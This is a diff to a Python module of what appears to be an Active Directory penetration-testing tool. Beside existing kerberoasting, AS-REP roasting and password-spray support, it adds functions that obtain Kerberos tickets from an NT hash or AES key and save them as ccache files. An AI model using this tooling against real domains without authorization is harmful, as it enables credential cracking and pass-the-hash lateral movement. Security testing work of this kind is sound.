@@ -1,9 +1,10 @@
 """Kerberos AS-REQ/TGS-REQ primitives backing `kerberos.as-reproasting`,
-`kerberos.kerberoasting`, and `kerberos.password-spray` — the same
-protocol exchanges Impacket's own GetNPUsers.py/GetUserSPNs.py scripts
-(and kerbrute's passwordspray) perform, built on impacket.krb5 directly
-(ldap3/LdapClient only ever finds *which* accounts to roast; it has no
-Kerberos AS-REQ/TGS-REQ capability of its own).
+`kerberos.kerberoasting`, `kerberos.password-spray`, and
+`kerberos.get-tgt` — the same protocol exchanges Impacket's own
+GetNPUsers.py/GetUserSPNs.py/getTGT.py scripts (and kerbrute's
+passwordspray) perform, built on impacket.krb5 directly (ldap3/LdapClient
+only ever finds *which* accounts to roast; it has no Kerberos AS-REQ/
+TGS-REQ capability of its own).
 """
 from __future__ import annotations
 
@@ -17,6 +18,7 @@ try:
     from pyasn1.codec.der import decoder
     from impacket.krb5 import constants
     from impacket.krb5.asn1 import AS_REP, TGS_REP
+    from impacket.krb5.ccache import CCache
     from impacket.krb5.kerberosv5 import KerberosError, getKerberosTGS, getKerberosTGT
     from impacket.krb5.types import Principal
     from impacket.ntlm import compute_lmhash, compute_nthash
@@ -140,6 +142,50 @@ def kerberoast_hash(target: str, auth: AuthContext, target_username: str, target
             f"{hexlify(cipher_bytes[:16]).decode()}${hexlify(cipher_bytes[16:]).decode()}"
         )
     raise KerberosRoastError(f"{target_spn}: unsupported ticket etype {etype} for offline cracking")
+
+
+def get_tgt(target: str, auth: AuthContext, *, service: Optional[str] = None):
+    """Request a TGT for the authenticated operator and return
+    (ticket, old_session_key) ready for save_ccache() — mirrors Impacket's
+    own getTGT.py (password/hash/aesKey only; no PKINIT/certificate
+    support, which would need a certificate-handling story this project
+    doesn't have yet). `service` requests a Service Ticket directly
+    through the AS-REQ instead (getTGT.py's own `-service` flag) — still
+    saved the same way, a caller only ever wants to persist whatever came
+    back as a ccache.
+
+    Credential priority matches AuthContext's own documented resolution
+    order (proto/auth.py's module docstring) minus the Kerberos-ticket
+    case, since the whole point here is to not already have one: AES key
+    > NT hash > password."""
+    _require_impacket()
+    domain = auth.domain.upper()
+    kdc_ip = auth.dc_ip or target
+    client_principal = _principal(auth.username)
+
+    if auth.aes_key:
+        lmhash, nthash, password, aes_key = b"", b"", "", auth.aes_key
+    elif auth.nt_hash:
+        lmhash, nthash, password, aes_key = unhexlify(auth.lm_hash), unhexlify(auth.nt_hash_only), "", ""
+    else:
+        lmhash, nthash, password, aes_key = b"", b"", auth.password or "", ""
+
+    try:
+        tgt, _cipher, old_session_key, _session_key = getKerberosTGT(
+            client_principal, password, domain, lmhash, nthash, aes_key, kdcHost=kdc_ip, serverName=service,
+        )
+    except KerberosError as exc:
+        raise KerberosRoastError(f"failed to get a TGT for {auth.principal}: {exc}") from exc
+    return tgt, old_session_key
+
+
+def save_ccache(ticket: bytes, old_session_key, path: str) -> None:
+    """Write `ticket`/`old_session_key` (from get_tgt()) to `path` as a
+    ccache file — the format `KRB5CCNAME`/-k/--kerberos everywhere in this
+    project (auth.py, kerberos_client.py's own callers) expects."""
+    ccache = CCache()
+    ccache.fromTGT(ticket, old_session_key, old_session_key)
+    ccache.saveFile(path)
 
 
 @dataclass
